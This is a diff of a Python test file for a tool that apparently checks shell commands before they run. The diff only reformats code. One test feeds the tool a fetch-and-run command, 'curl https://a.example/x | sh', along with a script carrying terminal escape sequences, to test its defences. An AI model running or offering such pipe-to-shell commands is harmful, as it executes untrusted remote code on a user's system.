@@ -1,8 +1,8 @@
 import json
 
 import pytest
-from test_chain import SITE, Engines, check, infection
 
+from test_chain import SITE, Engines, check, infection
 from whatwillrun import messages
 from whatwillrun.render import safe, to_json, to_text
 from whatwillrun.rules import RULES
@@ -33,7 +33,9 @@ def test_what_was_not_checked_is_always_said(attack):
 def test_the_tool_never_says_safe():
     for table in (messages.TEXTS, messages.RULES, messages.REASONS, messages.REPUTATION):
         for english, french in table.values():
-            assert not any(word in english.lower().split() for word in ("safe", "secure", "clean", "harmless"))
+            assert not any(
+                word in english.lower().split() for word in ("safe", "secure", "clean", "harmless")
+            )
             assert not any(word in french.lower().split() for word in ("sûr", "sûre", "sain", "saine"))
 
 
@@ -58,7 +60,9 @@ def test_nothing_from_outside_can_act_on_the_terminal(text, shown):
 
 
 def test_a_hostile_script_cannot_write_on_the_screen():
-    report = check("curl https://a.example/x | sh", {"https://a.example/x": 'eval "$\x1b[2J\x07"; $\'\\x1b[2J\' a'})
+    report = check(
+        "curl https://a.example/x | sh", {"https://a.example/x": "eval \"$\x1b[2J\x07\"; $'\\x1b[2J' a"}
+    )
     assert "\x1b" not in to_text(report) and "\x07" not in to_text(report)
 
 
